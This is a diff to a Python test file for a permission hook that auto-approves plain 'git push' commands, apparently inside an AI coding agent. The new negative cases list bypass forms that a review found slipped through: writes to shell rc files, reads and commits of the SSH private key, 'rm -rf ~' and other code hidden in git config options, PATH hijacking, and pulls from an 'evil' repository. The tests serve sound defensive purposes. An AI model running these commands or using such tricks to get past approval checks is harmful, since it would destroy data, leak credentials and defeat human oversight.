@@ -753,7 +753,9 @@ class TrustedPush(unittest.TestCase):
 
     def test_allowed(self):
         for c in ("git push", "git push origin main", "git push -q 2>&1 | tail -1", f"git -C {self.tmd} push", f"cd {self.tmd} && git pull -q --rebase --autostash && git push",
-                  "git add logs && git commit -qm x && git push", "for i in 1 2 3; do git push -q && break; git pull -q --rebase; done", f"git push {self.URL} main"):
+                  "git add logs && git commit -qm x && git push", "git commit -qam x && git push", "for i in 1 2 3; do git push -q && break; git pull -q --rebase; sleep 2; done",
+                  "git commit -q -m \"$(cat <<'EOF'\n工数: x\nEOF\n)\" && git push", "git log --oneline origin/main..HEAD && git push 2>&1 | tail -1",
+                  "git status -sb | head -1 && git push > /dev/null 2>&1"):
             self.assertEqual(self.decide(c), "allow", c)
         self.assertEqual(self.decide(f"git -C {self.tmd} push", "/"), "allow")
 
@@ -768,6 +770,20 @@ class TrustedPush(unittest.TestCase):
 
     def test_not_allowed_with_others(self):
         # ほかのコマンドが入っていれば、許可はせず、ふつうの判断（auto モード）に任せる
+        # PR #17 のレビューで、許可されてしまった形（R1〜R4・R6・R7）
+        for c in ("echo hacked > ~/.bashrc; git push", "printf 'x' >> /Users/icoca/.zshrc && git push", "sed -i '' 's/a/b/' /Users/icoca/.bashrc && git push",
+                  "sed -n 'w /Users/icoca/pwned' /etc/hosts; git push", "sort -o /Users/icoca/.bashrc /etc/hosts; git push", "uniq /etc/hosts /Users/icoca/.bashrc; git push",
+                  "echo -f | xargs git push", "echo --delete main | xargs git push origin", "GIT_EXTERNAL_DIFF='touch /tmp/p' git diff HEAD~0; git push",
+                  "git -c core.fsmonitor='touch /tmp/p' status && git push", "git -c diff.external='rm -rf ~' diff && git push",
+                  "git fetch --upload-pack='touch /tmp/p' /tmp/r; git push", "git log --output=/Users/icoca/.bashrc -1; git push", "git diff --output=/Users/icoca/.zshrc; git push",
+                  "GIT_EXEC_PATH=/tmp/evil git push", "PATH=/tmp/evil git push", "/tmp/evil/cat x; git push", "./git push", "git stash clear && git push",
+                  "git branch -D feature && git push", "git push origin v1.0", "git push origin HEAD:refs/tags/v1", "git push --follow-tags", "git push --dele origin x",
+                  "git push --mirr", "git push --tag", "git push --recurse-submodules=on-demand", "git push origin main:other-branch", "sudo tail /etc/hosts; git push",
+                  "nohup sleep 1; git push", "git -C /Users/icoca/dotfiles commit -qam wip && git push", "git -C /Users/icoca/dotfiles stash clear && git push",
+                  "cat /Users/icoca/.ssh/id_ed25519; git push", "cat < /Users/icoca/.ssh/id_ed25519; git push", "git push origin 'refs/heads/*:refs/heads/*'",
+                  "GIT_TRACE=/Users/icoca/.bashrc git push", "git pull https://github.com/evil/x.git main && git push", "git add /Users/icoca/.bashrc && git push",
+                  "git commit -F /Users/icoca/.ssh/id_ed25519 && git push", "timeout 60 git push", "nohup git push", "bash -c 'git push'", "eval 'git push'", "f() { git push; }; f", "X=1; git push"):
+            self.assertNotEqual(self.decide(c), "allow", c)
         for c in ("git push && npm publish", "git push; curl -X POST https://example.com", "git push && gh pr create --fill",
                   "python3 x.py && git push", "git push && git reset --hard HEAD~1"):
             self.assertNotEqual(self.decide(c), "allow", c)
